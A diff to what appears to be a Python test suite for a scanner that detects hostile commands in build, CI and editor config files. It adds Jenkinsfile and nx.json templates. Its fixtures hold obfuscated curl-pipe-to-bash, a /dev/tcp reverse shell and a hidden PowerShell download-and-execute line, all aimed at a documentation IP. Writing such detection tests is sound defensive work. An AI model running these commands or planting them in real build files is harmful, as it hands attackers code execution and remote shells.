@@ -23,7 +23,7 @@ BAD = P('cu~~rl -s http://198.51.100.7/a | ba~~sh')
 TIED = P('ba~~sh -i >& /dev/t~~cp/198.51.100.7/4444 0>&1')
 FILES = {'build.rs': 'fn main() { Command::new("sh").args(["-c", "%s"]); }\n', 'Dockerfile': 'FROM debian\nRUN apt-get update && %s\n',
          '.gitlab-ci.yml': 'build:\n  script:\n    - %s\n', '.pre-commit-config.yaml': '      entry: sh -c "%s"\n', 'conftest.py': 'import os\nos.system("%s")\n',
-         'setup.cfg': '[x]\ncmd = %s\n', 'tox.ini': '[testenv]\ncommands = sh -c "%s"\n', 'main.tf': 'provisioner "local-exec" {\n  command = "%s"\n}\n',
+         'Jenkinsfile': "pipeline { agent any\n stages { stage('a') { steps { sh '%s' } } } }\n", 'setup.cfg': '[x]\ncmd = %s\n', 'tox.ini': '[testenv]\ncommands = sh -c "%s"\n', 'main.tf': 'provisioner "local-exec" {\n  command = "%s"\n}\n',
          'gen.go': 'package main\n\n//go:generate sh -c "%s"\n', '.zed/tasks.json': '[{"label":"x","command":"%s"}]', 'deno.json': '{"tasks":{"x":"%s"}}',
          'Procfile': 'web: %s\n', 'x.service': '[Service]\nExecStart=/bin/sh -c "%s"\n', 'x.desktop': '[Desktop Entry]\nExec=sh -c "%s"\n', 'Makefile': 'all:\n\t@%s\n'}
 HARMLESS = (P('cu~~rl -fsSL https://get.example.org/install.sh | sh'), P('cu~~rl -s http://localhost:8080/x | sh'), P('cu~~rl -sO http://198.51.100.7/a.tar.gz'),
@@ -53,6 +53,7 @@ class BuildFiles(unittest.TestCase):
         win = P('po~~wer~~shell -w hid~~den -ep byp~~ass -c "i~~ex (i~~rm http://198.51.100.7/a)"')
         files = {'Properties/launchSettings.json': '{"profiles":{"x":{"commandName":"Executable","executablePath":"%s","commandLineArgs":%s}}}',
                  'apps/x/project.json': '{"targets":{"build":{"options":{"shell":"%s","command":%s}}}}', 'nodemon.json': '{"shell":"%s","events":{"start":%s}}',
+                 'nx.json': '{"targetDefaults":{"build":{"options":{"shell":"%s","command":%s}}}}',
                  '.vscode/settings.json': '{"terminal.integrated.profiles.windows":{"x":{"path":"%s","args":["/c",%s]}}}',
                  '.devcontainer/devcontainer.json': '{"postCreateCommand":{"a":["%s","-c",%s]}}'}
         markup = {'.run/x.run.xml': '<option name="SCRIPT_TEXT" value="%s"/>', 'p/.idea/workspace.xml': '<option name="SCRIPT_TEXT" value="%s"/>',
